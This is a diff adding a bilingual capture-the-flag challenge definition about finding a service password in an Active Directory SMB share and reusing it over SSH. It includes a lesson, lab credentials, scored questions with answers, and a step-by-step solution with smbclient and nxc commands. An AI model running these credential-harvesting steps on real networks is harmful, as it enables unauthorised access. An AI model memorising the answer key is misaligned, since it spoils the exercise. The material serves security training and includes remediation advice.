@@ -1,0 +1,160 @@
+id: ad03-shares
+path: ad
+area: ad
+level: medio
+score: 5
+order: 3
+tags: [ad, active-directory, smb, condivisioni, credenziali, riuso-password]
+guides: [metodo, password]
+cwes: [522, 260]
+title: {it: "AD · Segreti nelle condivisioni SMB", en: "AD · Secrets in SMB shares"}
+summary:
+  it: "Le condivisioni di rete sono piene di script e appunti dimenticati. Con un utente di dominio qualunque, cerca una password lasciata in uno script di backup e usala sul server del database."
+  en: "Network shares are full of forgotten scripts and notes. As an ordinary domain user, find a password left in a backup script and use it on the database server."
+lesson:
+  it: |
+    ## Condivisioni di rete: la miniera dei segreti
+
+    In quasi ogni dominio esistono condivisioni SMB (`\\server\IT`, `\\server\scripts`,
+    `\\server\profili`) leggibili da tutti gli utenti autenticati. Dentro ci finiscono di tutto:
+    script di logon, file batch di manutenzione, backup, fogli con "le password da ricordare".
+
+    E' una delle fonti di credenziali piu' ricche in un test reale, perche':
+    - uno script che si automatizza deve spesso **contenere la password** del servizio che usa;
+    - i file restano li' per anni, anche quando l'account e' ancora valido.
+
+    Strumenti:
+    - `smbclient -L //server -U 'dominio\utente'` elenca le condivisioni.
+    - `smbclient //server/IT -U 'dominio\utente'` entra e `get` scarica i file.
+    - `nxc smb server -u ... -p ... --shares` elenca le condivisioni leggibili/scrivibili; moduli
+      come `spider_plus` le percorrono in cerca di file interessanti.
+
+    Difesa: niente credenziali dentro gli script (usare account gestiti / gMSA o un vault),
+    permessi stretti sulle condivisioni, e revisione periodica di cosa e' leggibile da "tutti".
+  en: |
+    ## Network shares: the secret mine
+
+    Almost every domain has SMB shares (`\\server\IT`, `\\server\scripts`, `\\server\profiles`)
+    readable by all authenticated users. Everything ends up in them: logon scripts, maintenance
+    batch files, backups, spreadsheets with "passwords to remember".
+
+    It is one of the richest credential sources in a real test, because:
+    - a script that automates something often has to **contain the password** of the service it uses;
+    - files sit there for years, even when the account is still valid.
+
+    Tools:
+    - `smbclient -L //server -U 'domain\user'` lists the shares.
+    - `smbclient //server/IT -U 'domain\user'` opens one and `get` downloads files.
+    - `nxc smb server -u ... -p ... --shares` lists readable/writable shares; modules like
+      `spider_plus` walk them looking for interesting files.
+
+    Defense: no credentials inside scripts (use managed accounts / gMSA or a vault), tight share
+    permissions, and periodic review of what is readable by "everyone".
+briefing:
+  it: |
+    **Incarico.** Sei sulla rete **corp 10.66.103.0/24** di *Verix* con le credenziali di un
+    dipendente qualunque:
+
+    - utente: `j.rossi`
+    - password: `Autunno2025!`
+    - dominio: **verix.local** — domain controller **dc1** a **10.66.103.10**
+
+    C'e' un server database, **srv-db** a **10.66.103.20** (SSH).
+
+    **Obiettivo.** Esplora le condivisioni SMB del dominio, trova una credenziale di servizio
+    lasciata in un file, e usala per entrare su **srv-db**. La flag e' in
+    `/home/svc_sql/user.txt`.
+
+    > Le condivisioni "di reparto" sono spesso leggibili da tutti. Guarda cosa c'e' dentro.
+  en: |
+    **Engagement.** You are on *Verix*'s **corp 10.66.103.0/24** network with an ordinary
+    employee's credentials:
+
+    - user: `j.rossi`
+    - password: `Autunno2025!`
+    - domain: **verix.local** — domain controller **dc1** at **10.66.103.10**
+
+    There is a database server, **srv-db** at **10.66.103.20** (SSH).
+
+    **Objective.** Explore the domain's SMB shares, find a service credential left in a file, and use
+    it to log in to **srv-db**. The flag is in `/home/svc_sql/user.txt`.
+
+    > "Department" shares are often readable by everyone. Look at what's inside.
+networks:
+  - {name: corp, subnet: 10.66.103.0/24, attacker: true}
+hosts:
+  - {name: dc, build: dc, hostname: dc1, ips: {corp: 10.66.103.10}, mem_mb: 640, cpus: 1}
+  - {name: srv, build: srv, hostname: srv-db, ips: {corp: 10.66.103.20}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: foothold, title: {it: "Accesso a srv-db", en: "Foothold on srv-db"}, points: 70, host: srv, path: /home/svc_sql/user.txt, owner: "svc_sql:svc_sql", mode: "0600"}
+questions:
+  - id: share-name
+    points: 15
+    prompt: {it: "In quale condivisione hai trovato lo script con la password?", en: "In which share did you find the script with the password?"}
+    answers: ["IT", "re:(?i)\\\\?IT\\$?"]
+    placeholder: "nome condivisione"
+  - id: leaked-account
+    points: 15
+    prompt: {it: "Quale account di servizio era scritto nello script?", en: "Which service account was written in the script?"}
+    answers: ["svc_sql", "re:(?i)svc.?sql"]
+    placeholder: "svc_..."
+solution:
+  it: |
+    Parti dalla macchina d'attacco sulla rete **corp** (10.66.103.0/24), con le credenziali di
+    `j.rossi`.
+
+    ## 1. Elenca le condivisioni
+    ```
+    nxc smb 10.66.103.10 -u j.rossi -p 'Autunno2025!' --shares
+    smbclient -L //10.66.103.10 -U 'VERIX\j.rossi%Autunno2025!'
+    ```
+    Oltre alle condivisioni di sistema c'e' **IT**, leggibile.
+
+    ## 2. Scarica e leggi lo script di backup
+    ```
+    smbclient //10.66.103.10/IT -U 'VERIX\j.rossi%Autunno2025!' -c 'ls; get backup_sql.cmd'
+    cat backup_sql.cmd
+    ```
+    Lo script contiene la password in chiaro dell'account di servizio: `svc_sql` /
+    `P@ssw0rd-SQL-2026`.
+
+    ## 3. Riusa la credenziale su srv-db (flag)
+    ```
+    nxc ssh 10.66.103.20 -u svc_sql -p 'P@ssw0rd-SQL-2026' -x 'cat /home/svc_sql/user.txt'
+    # oppure: ssh svc_sql@10.66.103.20
+    ```
+
+    ## Perche' e' grave / come si corregge
+    - **Password nello script sulla condivisione** (CWE-522, CWE-260): leggibile da ogni utente del
+      dominio. *Fix:* niente credenziali negli script; usare account gestiti (gMSA) o un vault,
+      restringere i permessi della condivisione.
+    - **Riuso della stessa password** sul server database. *Fix:* credenziali distinte per servizio.
+  en: |
+    Start from the attacker box on the **corp** network (10.66.103.0/24), with `j.rossi`'s
+    credentials.
+
+    ## 1. List the shares
+    ```
+    nxc smb 10.66.103.10 -u j.rossi -p 'Autunno2025!' --shares
+    smbclient -L //10.66.103.10 -U 'VERIX\j.rossi%Autunno2025!'
+    ```
+    Besides the system shares there is **IT**, which is readable.
+
+    ## 2. Download and read the backup script
+    ```
+    smbclient //10.66.103.10/IT -U 'VERIX\j.rossi%Autunno2025!' -c 'ls; get backup_sql.cmd'
+    cat backup_sql.cmd
+    ```
+    The script holds the service account's cleartext password: `svc_sql` / `P@ssw0rd-SQL-2026`.
+
+    ## 3. Reuse the credential on srv-db (flag)
+    ```
+    nxc ssh 10.66.103.20 -u svc_sql -p 'P@ssw0rd-SQL-2026' -x 'cat /home/svc_sql/user.txt'
+    # or: ssh svc_sql@10.66.103.20
+    ```
+
+    ## Why it matters / how to fix
+    - **Password in the script on the share** (CWE-522, CWE-260): readable by every domain user.
+      *Fix:* no credentials in scripts; use managed accounts (gMSA) or a vault, tighten the share
+      permissions.
+    - **Password reuse** on the database server. *Fix:* distinct credentials per service.
